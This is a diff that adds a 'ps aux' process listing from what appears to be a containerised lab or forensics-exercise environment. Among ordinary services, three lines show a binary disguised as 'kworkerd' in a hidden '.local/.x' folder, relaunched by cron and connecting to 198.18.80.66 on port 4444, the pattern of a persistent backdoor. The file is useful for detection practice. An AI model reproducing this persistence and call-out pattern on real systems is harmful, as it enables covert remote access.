@@ -1,0 +1,19 @@
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1  0.0  0.0   1108    84 pts/0    Ss   18:49   0:00 /sbin/docker-init -- faro
+root           7  0.0  0.0   2588  1628 pts/0    S+   18:49   0:00 sleep infinity
+root          24  0.0  0.0   4064  1888 pts/0    S+   18:49   0:00 /bin/bash /usr/local/bin/faro
+root          27  0.0  0.0   4064  1780 pts/0    S+   18:49   0:00 /bin/bash /usr/local/bin/faro
+root          58  0.0  0.0 150024  2716 ?        Ssl  18:49   0:00 rsyslogd
+root          63  0.0  0.0  11792  5224 ?        Ss   18:49   0:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
+root          66  0.0  0.0  14716  2424 ?        Ss   18:49   0:00 nginx: master process nginx
+www-data      67  0.0  0.0  15084  3880 ?        S    18:49   0:00 nginx: worker process
+www-data      68  0.0  0.0  15084  3880 ?        S    18:49   0:00 nginx: worker process
+www-data      69  0.0  0.0  15084  3880 ?        S    18:49   0:00 nginx: worker process
+www-data      70  0.0  0.0  15084  3880 ?        S    18:49   0:00 nginx: worker process
+root          72  0.0  0.0   3864  1628 ?        Ss   18:49   0:00 cron
+profesor    1709  0.0  0.0   3316  2080 ?        S    19:02   0:00 /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+root        1998  0.0  0.0   6420  3176 ?        S    19:05   0:00 CRON
+profesor    2000  0.0  0.0   2680  1708 ?        Ss   19:05   0:00 /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor    2001  0.0  0.0   3316  2164 ?        S    19:05   0:00 /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+root        2049  0.0  0.0   2588  1536 pts/0    S+   19:05   0:00 sleep 2
+root        2056 66.6  0.0   6408  3848 ?        Rs   19:05   0:00 ps aux
